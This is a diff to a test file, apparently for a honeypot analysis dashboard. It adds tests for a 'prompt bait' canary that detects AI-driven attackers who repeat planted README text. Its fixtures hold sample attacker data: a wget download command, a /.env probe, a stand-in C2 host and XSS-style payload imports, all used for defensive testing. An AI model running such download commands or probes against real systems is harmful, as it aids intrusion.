@@ -15,8 +15,12 @@ import { SidebarProvider } from "@/components/ui/sidebar"
 import { TooltipProvider } from "@/components/ui/tooltip"
 import { analysisOf, enrichmentOf } from "@/lib/analysis"
 import { artifactOf } from "@/lib/artifacts"
-import { guessType, itemHref, valueItem } from "@/lib/notebook/items"
-import { eventValue } from "@/lib/notebook/types"
+import { SnapshotLine } from "@/components/notebook/shared"
+import { canaryOf } from "@/lib/canary"
+import { translator } from "@/lib/i18n"
+import { exportMarkdown } from "@/lib/notebook/export"
+import { canaryItem, guessType, itemHref, seenIn, valueItem } from "@/lib/notebook/items"
+import { eventValue, keyOf, readSnapshot } from "@/lib/notebook/types"
 import { staticOf } from "@/lib/static-analysis"
 import type { GideonEvent } from "@/lib/types"
 import { assertNoLiveMarkup, ATTR_BREAK, SCRIPT } from "./payloads"
@@ -73,6 +77,8 @@ const COMMAND = ev({ ID: "s1", DateTime: at(47), ...LOGIN, Command: `wget ${URL_
 const UPLOAD = http({ ID: "s1", DateTime: at(44), Msg: "Artifact captured", Artifact: FILE })
 const VERDICT = analysis({ ID: "s1", DateTime: at(43), Analysis: { Status: "ok", Summary: "Used T1105.", Risk: "high", Techniques: ["T1059.004"], IOCs: ["192.0.2.9", "x.sh", "c2.example.com", "something odd"] } })
 const CANARY = canary({ ID: "s1", DateTime: at(42) })
+const BAIT_ID = "prompt-bait-ssh-22-readme-0123456789"
+const BAIT = canary({ ID: "s1", DateTime: at(41), Canary: { CanaryID: BAIT_ID, Type: "prompt_bait", Label: "README note", Where: "command", Action: "echo", FirstHit: true, HitCount: 1 } })
 const WEB = http({ ID: "h1", DateTime: at(20), RequestURI: "/.env", UserAgent: "scanner/1.0" })
 const ALL = [ev({ ID: "s1", DateTime: at(50), Status: "Start", ...LOGIN }), COMMAND, UPLOAD, VERDICT, CANARY, WEB]
 
@@ -170,6 +176,25 @@ describe("pages", () => {
     expect(offered().some((x) => x.startsWith("session: "))).toBe(true)
     expect(stars()).toHaveLength(1)
   })
+  it("AI-driven attackers: the prompt bait a session took", async () => {
+    nav.search = "range=all&tab=ai"
+    log.events = newestFirst([...ALL, BAIT])
+    show(<AttackPage />)
+    await expectOffered("canary: README note")
+  })
+})
+
+it("prompt bait keeps its ID, type and action, and shows and exports them", () => {
+  const item = canaryItem(canaryOf(BAIT)!, seenIn(BAIT))
+  expect(keyOf(item.type, item.value)).toBe(`canary:${BAIT_ID}`)
+  const snapshot = readSnapshot(item.snapshot)
+  expect(snapshot).toMatchObject({ title: "README note", ip: A, canaryType: "prompt_bait", canaryAction: "echo" })
+  const saved = { key: `canary:${BAIT_ID}`, type: item.type, value: item.value, snapshot, addedAt: at(1), comments: [] }
+  const { container } = show(<SnapshotLine item={saved} />)
+  expect(container.textContent).toContain("Prompt bait")
+  expect(container.textContent).toContain("What it did: Repeated the planted text")
+  const md = exportMarkdown([{ id: "1", title: "Case", status: "open", summary: "", createdAt: at(1), updatedAt: at(1), items: [saved], entries: [] }], null, translator("en"), { raw: false, now: at(0) })
+  for (const text of [BAIT_ID, "` prompt_bait `", "What it did: ` echo `"]) expect(md).toContain(text)
 })
 
 describe("panels", () => {
@@ -178,6 +203,7 @@ describe("panels", () => {
     ["a request", WEB, [IP, "path: /.env", "client: scanner/1.0"]],
     ["a captured file", UPLOAD, [`sha256: ${SHA}`, `sha1: ${SHA1}`, `md5: ${MD5}`]],
     ["a used canary", CANARY, ["canary: Backup key"]],
+    ["prompt bait", BAIT, ["canary: README note"]],
   ])("the event of %s", async (_, event, names) => {
     openPanel((d) => d.openEvent(event))
     await expectOffered(...names)
